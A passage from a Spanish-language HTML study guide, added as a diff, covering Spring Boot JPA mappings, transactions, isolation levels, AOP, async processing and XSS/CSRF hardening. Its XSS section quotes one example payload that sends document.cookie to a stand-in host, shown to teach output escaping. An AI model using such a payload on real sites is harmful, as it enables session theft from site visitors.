+    @OneToMany(mappedBy = "usuario", cascade = CascadeType.PERSIST, fetch = FetchType.LAZY)
+    private List&lt;Pedido&gt; pedidos;
+}
+
+// Lado del HIJO (Pedido) - OWNER
+@Entity
+public class Pedido {
+    @Id @GeneratedValue
+    private Long id;
+
+    @ManyToOne(fetch = FetchType.LAZY)
+    @JoinColumn(name = "usuario_id", nullable = false) // Foreign Key real
+    private Usuario usuario;
+}</code></pre>
+
+            <h3>6.3 @ManyToMany (Muchos a Muchos)</h3>
+            <p>Requiere una tabla intermedia. Spring JPA la genera automáticamente si no se especifica, pero en
+                producción <strong>siempre</strong> se debe definir explícitamente para controlar nombres y claves.</p>
+            <pre><code>@Entity
+public class Producto {
+    @ManyToMany(fetch = FetchType.LAZY)
+    @JoinTable(
+        name = "producto_categoria", // Tabla intermedia
+        joinColumns = @JoinColumn(name = "producto_id"),
+        inverseJoinColumns = @JoinColumn(name = "categoria_id")
+    )
+    private Set&lt;Categoria&gt; categorias;
+}</code></pre>
+
+            <h3>6.4 FetchType: LAZY vs EAGER</h3>
+            <table>
+                <thead>
+                    <tr>
+                        <th>Tipo</th>
+                        <th>Comportamiento</th>
+                        <th>Recomendación</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td><strong>LAZY</strong></td>
+                        <td>Carga los datos solo cuando se llama al getter.</td>
+                        <td><strong>USAR SIEMPRE</strong> (Default en @OneToMany, @ManyToMany).</td>
+                    </tr>
+                    <tr>
+                        <td><strong>EAGER</strong></td>
+                        <td>Carga los datos inmediatamente junto con la entidad padre.</td>
+                        <td><strong>EVITAR</strong>. Solo usar en @ManyToOne/@OneToOne si sabes que siempre necesitarás
+                            el dato asociado.</td>
+                    </tr>
+                </tbody>
+            </table>
+        </section>
+
+        <section id="column-opts">
+            <h2>7. Hardening de Modelos: Opciones de @Column</h2>
+            <p>El annotation <code>@Column</code> permite afinar cómo se genera el DDL y cómo se comporta la columna en
+                la DB.</p>
+
+            <pre><code>@Entity
+public class ProductoEjemplo {
+
+    // Nombre personalizado en la DB (snake_case es estándar)
+    @Column(name = "precio_unitario") 
+    private BigDecimal precio;
+
+    // Restricción de NOT NULL a nivel de DB
+    @Column(nullable = false) 
+    private String nombre;
+
+    // Restricción de unicidad (Unique Index)
+    @Column(unique = true, length = 100) 
+    private String sku;
+
+    // Precisión para decimales (CRÍTICO para dinero)
+    // precision: total dígitos, scale: dígitos después del punto
+    @Column(precision = 10, scale = 2) 
+    private BigDecimal costo;
+
+    // Definición SQL nativa (Override total)
+    @Column(columnDefinition = "TEXT") 
+    private String descripcionLarga;
+
+    // La columna no se incluye en INSERT/UPDATE (ej: creado_por_db)
+    @Column(insertable = false, updatable = false) 
+    private LocalDateTime fechaCreacion;
+}</code></pre>
+
+    <div id="jpa-id">
+        <h3>7.1 findById vs getReferenceById (Proxying)</h3>
+        <p>Como arquitecto, tenés que saber cuándo ir a la DB y cuándo no.</p>
+        <table>
+            <thead>
+                <tr>
+                    <th>Método</th>
+                    <th>Carga</th>
+                    <th>¿Cuándo usar?</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td><code>findById(id)</code></td>
+                    <td>Inmediata (Eager)</td>
+                    <td>Cuando necesitás los datos de la entidad YA para validarlos.</td>
+                </tr>
+                <tr>
+                    <td><code>getReferenceById(id)</code></td>
+                    <td>Lazy (Proxy)</td>
+                    <td>Para setear relaciones. Insertás un Pedido asociándolo a un ClienteID sin cargar el Cliente entero.</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+
+    <div id="jpa-adv">
+        <h3>7.2 El Arte de las Proyecciones (Data Sculpting)</h3>
+        <p>Como arquitecto, entendés que <strong>traer datos de más es deuda técnica</strong>. Spring Data JPA nos ofrece tres formas de "esculpir" la data para que solo lo necesario viaje por el cable.</p>
+        
+        <div class="alert alert-info">
+            <strong>Teoría:</strong> Las proyecciones no son simples DTOs; son una instrucción directa al motor de Hibernate para que el <code>SELECT</code> de SQL sea exacto. Esto reduce la latencia de red y el consumo de CPU en la serialización.
+        </div>
+
+        <h4>7.2.1 Proyecciones de Interfaz Cerradas</h4>
+        <p>Es la forma más eficiente. Spring crea un Proxy y el SQL es estrictamente limitado.</p>
+        <pre><code>public interface UsuarioResumenDTO {
+    String getNombre(); // Se mapea directo a la columna 'nombre'
+    String getEmail();
+}</code></pre>
+
+        <h4>7.2.2 Proyecciones Abiertas (SpEL)</h4>
+        <p>Si necesitás lógica en el DTO, usás SpEL. <strong>Atención:</strong> Aquí Spring trae la entidad entera porque no sabe qué campos vas a usar internamente.</p>
+        <pre><code>public interface UsuarioOpenDTO {
+    @Value("#{target.nombre + ' ' + target.apellido}")
+    String getNombreCompleto();
+}</code></pre>
+
+        <h4>7.2.3 Proyecciones de Clase (DTO Constructors)</h4>
+        <p>A diferencia de las interfaces, aquí usás el constructor en la query. Es más rígido pero no usa Proxies.</p>
+        <pre><code>@Query("SELECT new com.app.dto.UserDTO(u.nombre, u.email) FROM Usuario u")
+List&lt;UserDTO&gt; findByDto();</code></pre>
+
+        <p><strong>Senior Tip:</strong> Usá interfaces cerradas para el 90% de los casos. Son más rápidas de desarrollar y escalar.</p>
+    </div>
+
+    <div id="jpa-spec">
+        <h3>7.3 Specifications: Dominando la Criteria API</h3>
+        <p>La <strong>Criteria API</strong> es poderosa pero verbosa. Las <code>Specifications</code> la envuelven en una interfaz funcional elegante.</p>
+        
+        <div class="alert alert-warning">
+            <strong>Anatomía de una Specification:</strong>
+            <ul>
+                <li><strong>Root:</strong> Es tu entidad (el "FROM"). Te permite navegar por atributos y relaciones.</li>
+                <li><strong>CriteriaQuery:</strong> La cabecera de la consulta (SELECT, DISTINCT, ORDER BY).</li>
+                <li><strong>CriteriaBuilder:</strong> La fábrica de predicados (Equal, Like, GreaterThan, etc.).</li>
+            </ul>
+        </div>
+
+        <h4>7.3.1 Consultas con Relaciones (JOINs)</h4>
+        <p>¿Cómo filtro usuarios por el nombre de su país? Así de simple:</p>
+        <pre><code>public static Specification&lt;Usuario&gt; queVivaEn(String pais) {
+    return (root, query, cb) -> {
+        if (pais == null) return null;
+        // Hacemos el JOIN programáticamente
+        Join&lt;Usuario, Pais&gt; joinPais = root.join("pais"); 
+        return cb.equal(joinPais.get("nombre"), pais);
+    };
+}</code></pre>
+
+        <h4>7.3.2 Uso del Metamodelo (Tipo-Seguro)</h4>
+        <p>En lugar de usar strings como <code>"nombre"</code>, en un entorno senior usamos el <strong>JPA Metamodel</strong> generados como <code>Usuario_.nombre</code>. Esto garantiza que si cambiás el nombre de un campo en la entidad, el código NO compile hasta que lo arregles, evitando errores en runtime.</p>
+        
+        <pre><code>// Predicado ultra seguro
+cb.equal(root.get(Usuario_.ESTADO), "ACTIVO");</code></pre>
+
+        <p><strong>Concepto Master:</strong> Las Specifications son un <strong>Internal DSL</strong>. Permiten que la lógica de búsqueda sea un lenguaje propio de la app, facilitando el testing unitario de tus predicados.</p>
+    </div>
+</section>
+
+        <!-- SECCIÓN 3: PATRONES -->
+        <section id="patrones">
+            <h2>9. Patrones de Diseño en Spring Boot <span class="badge bg-spring">Spring</span></h2>
+
+            <h3>8.1 Patrón Strategy (Estrategia)</h3>
+            <p><strong>Problema:</strong> Tienes múltiples algoritmos para una misma tarea (ej: Enviar notificación por
+                Email, SMS o Push) y quieres evitar <code>if/else</code> gigantes.</p>
+            <p><strong>Implementación Spring:</strong> Usar inyección de dependencias con un <code>Map</code>.</p>
+
+            <pre><code>// 1. Interfaz
+public interface Notificador {
+    void enviar(String mensaje);
+    boolean soporta(TipoNotificacion tipo);
+}
+
+// 2. Implementaciones (Beans)
+@Component
+public class EmailNotificador implements Notificador { ... }
+
+@Component
+public class SMSNotificador implements Notificador { ... }
+
+// 3. Contexto (Servicio Principal)
+@Service
+public class ServicioNotificacion {
+    
+    @Autowired
+    private List&lt;Notificador&gt; notificadores; // Spring inyecta todas las implementaciones
+
+    public void notificar(TipoNotificacion tipo, String msg) {
+        // Buscamos la estrategia correcta dinámicamente
+        Notificador estrategia = notificadores.stream()
+            .filter(n -> n.soporta(tipo))
+            .findFirst()
+            .orElseThrow(...);
+        
+        estrategia.enviar(msg);
+    }
+}</code></pre>
+
+            <h3>8.2 Patrón Builder</h3>
+            <p><strong>Problema:</strong> Entidades o DTOs con muchos campos opcionales. Los constructores telescópicos
+                son ilegibles.</p>
+            <p><strong>Implementación:</strong> Usar Lombok <code>@Builder</code> o clase estática interna.</p>
+            <pre><code>@Data @Builder
+public class InformeDTO {
+    private String titulo;
+    private Date fecha;
+    private List&lt;String&gt; datos;
+    // ...
+}
+
+// Uso limpio
+InformeDTO informe = InformeDTO.builder()
+    .titulo("Ventas 2023")
+    .fecha(new Date())
+    .build();</code></pre>
+
+            <h3>8.3 Patrón Observer (Eventos de Aplicación)</h3>
+            <p><strong>Problema:</strong> Acoplamiento fuerte. El registro de usuario no debería saber que tiene que
+                enviar un email de bienvenida.</p>
+            <p><strong>Implementación:</strong> <code>ApplicationEventPublisher</code>.</p>
+            <pre><code>// 1. Definir Evento
+public class UsuarioRegistradoEvent extends ApplicationEvent {
+    private final Usuario usuario;
+    // constructor...
+}
+
+// 2. Publicar Evento (En el Service)
+@Autowired private ApplicationEventPublisher publisher;
+// ...
+        publisher.publishEvent(new UsuarioRegistradoEvent(this, usuario));
+
+        // 3. Escuchar Evento (En otro componente)
+        @Component
+        public class EmailListener {
+            @Async // Importante para no bloquear el request principal
+            @EventListener
+            public void manejarRegistro(UsuarioRegistradoEvent event) {
+                emailService.enviarBienvenida(event.getUsuario());
+            }
+        }</code></pre>
+
+    <div id="aop">
+        <h3>8.4 Aspectos (AOP): El Guardián Silencioso</h3>
+        <p>Como arquitectos, odiamos el "código sucio". La Programación Orientada a Aspectos (AOP) permite separar los <strong>Cross-cutting Concerns</strong> (temas transversales) de la lógica de negocio pura.</p>
+
+        <div class="alert alert-info">
+            <strong>Teoría Senior:</strong> Imagina que tu método de negocio es el relleno de un sándwich. El AOP es el "pan" que lo envuelve para agregarle sabor (logging, seguridad, transacciones) sin que el relleno sepa que el pan existe.
+        </div>
+
+        <h4>8.4.1 Conceptos Fundamentales</h4>
+        <ul>
+            <li><strong>Aspect:</strong> El módulo que agrupa la lógica transversal (ej. <code>AuditoriaAspect</code>).</li>
+            <li><strong>JoinPoint:</strong> Cualquier punto de ejecución donde podés meter mano (en Spring, siempre es la ejecución de un método).</li>
+            <li><strong>Pointcut:</strong> El "filtro" que decide en qué métodos se aplica el aspecto (ej. "todos los métodos de la capa Service").</li>
+            <li><strong>Advice:</strong> La acción que se ejecuta. Tipos: <code>@Before</code>, <code>@After</code>, <code>@AfterReturning</code>, <code>@AfterThrowing</code> y <code>@Around</code>.</li>
+        </ul>
+
+        <h4>8.4.2 Ejemplo 1: Auditoría de Seguridad (@Before)</h4>
+        <p>Registrar quién intenta llamar a un método antes de que ocurra.</p>
+        <pre><code>@Aspect
+@Component
+public class SeguridadAspect {
+    private static final Logger log = LoggerFactory.getLogger(SeguridadAspect.class);
+
+    // Se ejecuta ANTES de cualquier método en el paquete service
+    @Before("execution(* com.app.service.*.*(..))")
+    public void auditarAcceso(JoinPoint jp) {
+        String metodo = jp.getSignature().getName();
+        Object[] args = jp.getArgs();
+        log.info("🔥 Intento de acceso al método: " + metodo + " con argumentos: " + Arrays.toString(args));
+    }
+}</code></pre>
+
+        <h4>8.4.3 Ejemplo 2: Monitoreo de Performance (@Around)</h4>
+        <p>El <code>@Around</code> es el más potente porque tiene el control total: puede decidir si el método se ejecuta o no, y medir su tiempo exacto.</p>
+        <pre><code>@Aspect
+@Component
+public class PerformanceAspect {
+
+    @Around("execution(* com.app.repository.*.*(..))")
+    public Object medirTiempoRepository(ProceedingJoinPoint pjp) throws Throwable {
+        long start = System.currentTimeMillis();
+        
+        // Ejecución del método real
+        Object result = pjp.proceed(); 
+        
+        long end = System.currentTimeMillis();
+        log.info("⏱️ Query en " + pjp.getSignature().toShortString() + " tardó: " + (end - start) + "ms");
+        
+        return result;
+    }
+}</code></pre>
+
+        <h4>8.4.4 Anatomía de un Pointcut Expression</h4>
+        <p><code>execution(modifiers-pattern? ret-type-pattern declaring-type-pattern? name-pattern(param-pattern) throws-pattern?)</code></p>
+        <ul>
+            <li><code>*</code>: Cualquier tipo de retorno / Cualquier nombre.</li>
+            <li><code>..</code>: Cualquier cantidad de parámetros en cualquier paquete.</li>
+            <li><strong>Ejemplo:</strong> <code>execution(public * *(..))</code> -> Cualquier método público de la app.</li>
+        </ul>
+
+        <div class="alert alert-warning">
+            <strong>Casos de Uso Senior:</strong> Gestión de transacciones personalizada, manejo de reintentos (Retries) ante fallos de red, centralización de logs de errores, y validación de permisos complejos.
+        </div>
+    </div>
+
+    <div id="transacciones">
+        <h3>8.5 Gestión Maestra de Transacciones (@Transactional)</h3>
+        <p>Como ingenieros, entendemos que las transacciones no son solo para "guardar datos". Se trata de garantizar el estado consistente del sistema (ACID). Spring abstrae esto mediante el <strong>PlatformTransactionManager</strong>.</p>
+        
+        <h4>8.5.1 Propagación: ¿Cómo se comportan las transacciones unidas?</h4>
+        <p>La propagación define qué sucede cuando un método transaccional llama a otro. No todos los procesos deben morir si uno falla. Entender esto es la diferencia entre un "Junior" que usa default y un "Senior" que diseña flujos resilientes.</p>
+
+        <div class="carousel">
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>1. REQUIRED (El "Socio")</h5>
+                <p><strong>Analogía:</strong> "Si mis amigos ya están pagando la cuenta, que me lo anoten a mí también. Si estoy solo, abro mi propia cuenta".</p>
+                <p><strong>Comportamiento:</strong> Es el 90% de los casos. Si hay una transacción activa, se une. Si no, crea una nueva.</p>
+                <pre><code>@Transactional(propagation = Propagation.REQUIRED)
+public void crearFactura(Factura f) {
+    repo.save(f); // Se une al flujo del que lo llame
+}</code></pre>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>2. REQUIRES_NEW (El "Independiente")</h5>
+                <p><strong>Analogía:</strong> "No me importa quién esté pagando qué, yo quiero mi propia factura aparte y la voy a pagar ahora mismo".</p>
+                <p><strong>Comportamiento:</strong> Pausa la transacción actual y crea una nueva. Lo que pase en esta no afecta a la anterior (y viceversa) si se maneja con try-catch.</p>
+                <p><strong>Caso de Oro:</strong> Logs de Auditoría o Intentos de Login. Querés registrar que alguien intentó entrar aunque el login falle.</p>
+                <pre><code>@Transactional(propagation = Propagation.REQUIRES_NEW)
+public void registrarIntento(String user) {
+    auditRepo.save(new Audit(user)); // Se guarda SIEMPRE, ignore el rollback padre.
+}</code></pre>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>3. NESTED (El "Punto de Control")</h5>
+                <p><strong>Analogía:</strong> "Voy a intentar hacer esto, pero si me sale mal, solo quiero volver al paso anterior, no tirar todo mi trabajo a la basura".</p>
+                <p><strong>Comportamiento:</strong> Usa <code>Savepoints</code> de la DB. Si el método NESTED falla, hace rollback <strong>solo hasta su inicio</strong>. La transacción padre puede decidir seguir o fallar.</p>
+                <pre><code>@Transactional(propagation = Propagation.NESTED)
+public void calcularRegaloOpcional(Pedido p) {
+    // Si falla el cálculo del cupón, el Pedido principal SIGUE vivo.
+}</code></pre>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>4. MANDATORY (El "Dependiente")</h5>
+                <p><strong>Analogía:</strong> "Yo no tengo billetera. Si nadie está pagando ya, ni me molestes porque no puedo hacer nada".</p>
+                <p><strong>Comportamiento:</strong> Exige que ya exista una transacción. Si lo llamás "solo" (sin un @Transactional padre), lanza una <code>IllegalTransactionStateException</code>.</p>
+                <pre><code>@Transactional(propagation = Propagation.MANDATORY)
+public void descontarStock(Item i) {
+    // Solo debe ejecutarse si hay una Venta en curso.
+}</code></pre>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>5. SUPPORTS (El "Adaptable")</h5>
+                <p><strong>Analogía:</strong> "Si ya hay una fiesta, me sumo. Si no, me quedo en casa tranquilo, no hace falta armar DP".</p>
+                <p><strong>Comportamiento:</strong> Si hay transacción, la usa. Si no, corre de forma no-transaccional. Ideal para métodos de solo lectura.</p>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>6. NOT_SUPPORTED (El "Extraño")</h5>
+                <p><strong>Analogía:</strong> "Paren todo. Voy a hacer una llamada y cuando termine, seguimos con la cuenta".</p>
+                <p><strong>Comportamiento:</strong> Suspende la transacción actual. El código corre sin transacción. Al terminar, la transacción original se reanuda.</p>
+                <p><strong>Caso de Uso:</strong> Llamadas a APIs externas lentas (I/O) que no deben mantener bloqueada la conexión a la base de datos.</p>
+            </div>
+            <!-- slide -->
+            <div class="card p-3 mb-3">
+                <h5>7. NEVER (El "Prohibido")</h5>
+                <p><strong>Analogía:</strong> "Si alguien está pagando algo aquí, yo me voy. No trabajo bajo presión".</p>
+                <p><strong>Comportamiento:</strong> Lanza excepción si se intenta ejecutar dentro de una transacción.</p>
+            </div>
+        </div>
+
+        <h4>8.5.2 El Patrón de Fallo en Cascada</h4>
+        <div class="alert alert-info">
+            <strong>Arquitectura Senior:</strong> Cuando el método Padre es REQUIRED y llama a un Hijo REQUIRES_NEW, debés envolver la llamada al Hijo en un <code>try-catch</code> dentro del Padre si querés que el Padre siga vivo tras un error del Hijo.
+        </div>
+
+        <h4>8.5.2 Ejemplos Prácticos de Ingeniería</h4>
+        
+        <pre><code>@Service
+public class VentaService {
+    @Autowired private StockService stockService;
+    @Autowired private AuditService auditService;
+
+    @Transactional(propagation = Propagation.REQUIRED)
+    public void procesarVenta(Venta v) {
+        // 1. Transactional Required: Si esto falla, TODO vuelve atrás
+        stockService.descontar(v.getProducto(), v.getCantidad());
+        
+        try {
+            // 2. Transactional REQUIRES_NEW: Guardamos el log pase lo que pase
+            auditService.logIntento(v);
+        } catch(Exception e) { /* Loguear y seguir */ }
+
+        if (errorCritico) throw new RuntimeException(); 
+        // stockService hace Rollback, pero auditService NO porque fue REQUIRES_NEW
+    }
+}</code></pre>
+
+        <h4>8.5.3 Rollback Rules: El "Gotcha" de Senior</h4>
+        <p>Por defecto, Spring solo hace Rollback ante <strong>Unchecked Exceptions</strong> (RuntimeException, Error). Las Checked Exceptions (Exception, IOException) NO disparan rollback a menos que lo aclares.</p>
+        <div class="alert alert-info">
+            <strong>Arquitectura Limpia:</strong> Usá siempre <code>@Transactional(rollbackFor = Exception.class)</code> para cubrirte las espaldas contra cualquier falla inesperada.
+        </div>
+
+        <h4>8.5.4 Niveles de Aislamiento (Isolation): El Corazón de ACID</h4>
+        <p>Los niveles de aislamiento definen cómo se ven los cambios realizados por una transacción desde otras transacciones concurrentes. Es el compromiso entre <strong>Consistencia</strong> y <strong>Rendimiento</strong>.</p>
+
+        <h5>Los Fenómenos de Concurrencia</h5>
+        <ul>
+            <li><strong>Dirty Read (Lectura Sucia):</strong> Una transacción lee datos que otra transacción aún no ha confirmado (commit). Si la primera falla y hace rollback, la segunda leyó basura.</li>
+            <li><strong>Non-repeatable Read (Lectura No Repetible):</strong> Una transacción lee la misma fila dos veces y obtiene datos distintos porque otra transacción la modificó entre medio.</li>
+            <li><strong>Phantom Read (Lectura Fantasma):</strong> Una transacción realiza una consulta de rango dos veces y obtiene un número distinto de filas porque otra transacción insertó o eliminó registros.</li>
+        </ul>
+
+        <table>
+            <thead>
+                <tr>
+                    <th>Aislamiento</th>
+                    <th>Dirty Read</th>
+                    <th>Non-repeatable</th>
+                    <th>Phantom Read</th>
+                    <th>Rendimiento</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td><code>READ_UNCOMMITTED</code></td>
+                    <td class="text-danger">Permitido</td>
+                    <td class="text-danger">Permitido</td>
+                    <td class="text-danger">Permitido</td>
+                    <td>Máximo</td>
+                </tr>
+                <tr>
+                    <td><code>READ_COMMITTED</code> (Default)</td>
+                    <td class="text-success">Bloqueado</td>
+                    <td class="text-danger">Permitido</td>
+                    <td class="text-danger">Permitido</td>
+                    <td>Muy Alto</td>
+                </tr>
+                <tr>
+                    <td><code>REPEATABLE_READ</code></td>
+                    <td class="text-success">Bloqueado</td>
+                    <td class="text-success">Bloqueado</td>
+                    <td class="text-danger">Permitido</td>
+                    <td>Medio</td>
+                </tr>
+                <tr>
+                    <td><code>SERIALIZABLE</code></td>
+                    <td class="text-success">Bloqueado</td>
+                    <td class="text-success">Bloqueado</td>
+                    <td class="text-success">Bloqueado</td>
+                    <td>Bajo</td>
+                </tr>
+            </tbody>
+        </table>
+
+        <h4>8.5.5 Casos de Uso y Código</h4>
+
+        <pre><code>// 1. READ_COMMITTED (El Estándar)
+// Evitás leer basura, pero aceptás que los datos pueden cambiar
+@Transactional(isolation = Isolation.READ_COMMITTED)
+public void reporteGeneral() { ... }
+
+// 2. REPEATABLE_READ
+// Útil en procesos de edición largos donde necesitás que los datos no muten mientras procesás
+@Transactional(isolation = Isolation.REPEATABLE_READ)
+public void procesarEdicionLenta(Long id) {
+    Producto p1 = repo.findById(id).get(); 
+    // Si alguien hace update afuera, p1 sigue igual en esta transacción
+}
+
+// 3. SERIALIZABLE (El Búnker)
+// Bloquea rangos de tablas. Es letal para el rendimiento.
+// Caso de Uso: Transferencias bancarias o sistemas de reserva de asientos (Overbooking prevention).
+@Transactional(isolation = Isolation.SERIALIZABLE)
+public void transferenciaBancaria() { ... }</code></pre>
+
+        <div class="alert alert-danger">
+            <strong>Advertencia del Arquitecto:</strong> No subas de <code>READ_COMMITTED</code> a menos que tengas un motivo técnico real. La mayoría de los problemas de "bloqueos" en base de datos (Deadlocks) nacen de usar niveles de aislamiento más altos de lo necesario.
+        </div>
+    </div>
+
+    <div id="java8">
+        <h3>8.6 Modern Java: Stream API & Optional</h3>
+        <p>Basta de <code>for</code> infinitos. Declarativo es mejor.</p>
+        <pre><code>List&lt;String&gt; mails = usuarios.stream()
+    .filter(u -> u.isActivo())
+    .map(Usuario::getEmail)
+    .collect(Collectors.toList());</code></pre>
+        <p>Y para evitar el NullPointerException, usá <code>Optional</code> como retorno de tus búsquedas.</p>
+    </div>
+</section>
+
+<!-- SECCIÓN: ESCALABILIDAD & COMUNICACIÓN -->
+<section id="escalabilidad">
+    <h2>14. Comunicación, Escalabilidad & Eventos</h2>
+
+    <div id="cache-mini">
+        <h3>14.1 Caching Rápido</h3>
+        <p>La query más rápida es la que no se hace. El caching guarda el resultado de un método basado en sus parámetros.</p>
+        <div class="alert alert-info">
+            <strong>Teoría:</strong> Usa una estructura de clave-valor. La próxima vez que llames al método con el mismo ID, Spring intercepta la llamada y devuelve el valor del caché sin ejecutar el cuerpo del método.
+        </div>
+        <pre><code>@Cacheable(value = "productos", key = "#id")
+public ProductoDTO getDetalleLento(Long id) {
+    // Simula proceso pesado de 3 segundos
+    return repository.findById(id).orElseThrow();
+}</code></pre>
+        <p><strong>Casos de uso:</strong> Catálogos de productos, configuraciones globales, resultados de cálculos complejos que no cambian seguido.</p>
+    </div>
+
+
+    <div id="rest">
+        <h3>14.2 Integración Externa (RestTemplate)</h3>
+        <p>Para hablar con otras APIs. Aunque existe <code>WebClient</code>, <code>RestTemplate</code> sigue siendo el estándar en apps bloqueantes.</p>
+        <pre><code>public UserDTO fetchExternalUser(Long id) {
+    String url = "https://api.externa.com/users/" + id;
+    return restTemplate.getForObject(url, UserDTO.class);
+}</code></pre>
+        <p><strong>Senior Tip:</strong> Siempre configurá <strong>Timeouts</strong>. Si la API externa tarda 30 segundos, tu app se muere por falta de hilos disponibles.</p>
+    </div>
+
+    <div id="eventos">
+        <h3>14.3 Observer Pattern: Eventos de Aplicación</h3>
+        <p>Desacoplamiento total. En lugar de que el <code>UsuarioService</code> llame al <code>EmailService</code>, el <code>UsuarioService</code> simplemente "grita" que un usuario se registró.</p>
+        
+        <h4>Implementación en Spring MVC:</h4>
+        <pre><code>// 1. El Evento (POJO)
+public record UsuarioRegistradoEvent(Usuario usuario) {}
+
+// 2. El Publicador
+@Service
+public class UsuarioService {
+    @Autowired private ApplicationEventPublisher publisher;
+
+    public void registrar(Usuario u) {
+        repo.save(u);
+        publisher.publishEvent(new UsuarioRegistradoEvent(u));
+    }
+}
+
+// 3. El Listener (Estrategia/Observer)
+@Component
+public class NotificacionListener {
+    @EventListener
+    public void handleRegistro(UsuarioRegistradoEvent event) {
+        // Enviar mail, crear cupón de bienvenida, avisar a Slack, etc.
+    }
+}</code></pre>
+        <p><strong>Casos de Uso:</strong> Auditoría, notificaciones multi-canal, disparar procesos analíticos sin ensuciar la lógica de negocio principal.</p>
+    </div>
+</section>
+
+        <section id="concurrencia">
+            <h2>13. Concurrencia y Procesamiento Asíncrono</h2>
+            <p>En el modelo <strong>Thread-per-request</strong>, el servidor tiene un pool finito de hilos (Tomcat suele traer 200). Si cada request tarda 1 segundo en generar un PDF, con 200 usuarios concurrentes bloqueás el servidor entero (Thread Starvation). <strong>La asincronía es la solución.</strong></p>
+
+            <div class="alert alert-info">
+                <strong>Teoría de Hilos:</strong> Cuando usás <code>@Async</code>, Spring le quita el trabajo al hilo de Tomcat y se lo da a un pool interno. Tomcat queda libre para atender a otro usuario inmediatamente, devolviendo un <code>202 Accepted</code>.
+            </div>
+
+            <h3>13.1 Configuración: El Corazón del Sistema</h3>
+            <p>Nunca uses el executor por defecto de Spring (es un <code>SimpleAsyncTaskExecutor</code> que crea hilos sin límite y puede disparar un OOM). <strong>Siempre configurá un pool explícito.</strong></p>
+            <pre><code>@Configuration
+@EnableAsync
+public class AsyncConfig implements AsyncConfigurer {
+
+    @Override
+    @Bean(name = "taskExecutor")
+    public Executor getAsyncExecutor() {
+        ThreadPoolTaskExecutor executor = new ThreadPoolTaskExecutor();
+        executor.setCorePoolSize(10);      // Hilos activos siempre
+        executor.setMaxPoolSize(50);       // Máximo si la cola se llena
+        executor.setQueueCapacity(100);    // Capacidad de espera
+        executor.setThreadNamePrefix("AsyncThread-");
+        executor.initialize();
+        return executor;
+    }
+
+    // Manejo de errores en métodos void
+    @Override
+    public AsyncUncaughtExceptionHandler getAsyncUncaughtExceptionHandler() {
+        return (ex, method, params) -> {
+            log.error("Error asíncrono en {}: {}", method.getName(), ex.getMessage());
+        };
+    }
+}</code></pre>
+
+            <h3>13.2 Tipos de Procesamiento Asíncrono</h3>
+            
+            <h4>A. Fuego y Olvido (void)</h4>
+            <p>Ideal para emails, logs o disparar procesos de auditoría donde "te da igual" si fallan o tardan.</p>
+            <pre><code>@Async("taskExecutor")
+public void enviarMailBienvenida(String email) {
+    // Proceso que tarda 5 segundos... el usuario no los siente.
+    emailService.send(email);
+}</code></pre>
+
+            <h4>B. Con Resultado (CompletableFuture)</h4>
+            <p>Cuando necesitás que el proceso corra en paralelo pero eventualmente necesitás el resultado (ej. orquestar 3 llamadas a APIs externas al mismo tiempo).</p>
+            <pre><code>@Async("taskExecutor")
+public CompletableFuture&lt;UsuarioDTO&gt; findExterno(Long id) {
+    return CompletableFuture.completedFuture(api.getUser(id));
+}
+
+// Consumo:
+CompletableFuture&lt;User&gt; c1 = service.findExterno(1L);
+CompletableFuture&lt;User&gt; c2 = service.findExterno(2L);
+CompletableFuture.allOf(c1, c2).join(); // Espera a ambos en paralelo</code></pre>
+
+            <div class="alert alert-warning">
+                <strong>Trampas de Arquitecto (The Proxy Trap):</strong> 
+                <ul>
+                    <li><strong>Internal Calls:</strong> Si llamás a un método <code>@Async</code> desde otro método de la misma clase (<code>this.metodo()</code>), <strong>no será asíncrono</strong>. Spring usa proxies; necesitás llamar desde otra clase (Capa de Service a Capa de AsyncService).</li>
+                    <li><strong>Security Context:</strong> Por defecto, el <code>SecurityContext</code> (usuario logueado) NO se propaga a los hilos asíncronos. Necesitás configurar un <code>DelegatingSecurityContextAsyncTaskExecutor</code>.</li>
+                </ul>
+            </div>
+        </section>
+
+        <section id="seguridad">
+            <h2>17. Seguridad Hardening (XSS, CSRF y SQLi)</h2>
+            <p>La seguridad no es un "módulo" que se agrega al final; es una capa transversal. En una Web App, el eslabón más débil es siempre el manejo de los datos que vienen del usuario.</p>
+
+            <h4>10.1 Prevención de XSS (Cross-Site Scripting)</h4>
+            <p>El XSS ocurre cuando un atacante logra inyectar código JavaScript malicioso en tu página para que se ejecute en el navegador de otros usuarios (robando cookies, sesiones o haciendo phishing).</p>
+            
+            <div class="alert alert-danger">
+                <strong>Teoría del Ataque:</strong> Un usuario malintencionado guarda un comentario con el texto: <code>&lt;script&gt;fetch('https://hacker.com?c=' + document.cookie)&lt;/script&gt;</code>. Si lo mostrás sin escapar, ¡ejecutaste el robo de sesión de todos tus visitantes!
+            </div>
+
+            <h5>Manejo en Thymeleaf:</h5>
+            <ul>
+                <li><strong>Thymeleaf Escapa por Defecto:</strong> Cuando usás <code>th:text</code>, el motor convierte los caracteres especiales automáticamente (<code>&lt;</code> se vuelve <code>&amp;lt;</code>), neutralizando cualquier script.</li>
+                <li><strong>La Zona de Peligro (<code>th:utext</code>):</strong> "Unescaped Text". Solo usalo si el contenido es HTML verificado por vos (como un editor de texto enriquecido administrativo). <strong>NUNCA</strong> lo uses con datos directos del usuario.</li>
+            </ul>
+
+            <pre><code>// ✅ SEGURO: El script se muestra como texto inofensivo
+&lt;p th:text="${comentario.texto}"&gt;&lt;/p&gt;
+
+// ❌ PELIGRO DE MUERTE: El script se ejecuta en el navegador del cliente
+&lt;div th:utext="${comentario.texto}"&gt;&lt;/div&gt;</code></pre>
+
+            <h4>10.2 CSRF (Cross-Site Request Forgery)</h4>
+            <p>Ataque que obliga a un usuario autenticado a ejecutar acciones no deseadas (ej: cambiar email o password) desde un sitio externo malicioso.</p>
+            <div class="alert alert-info">
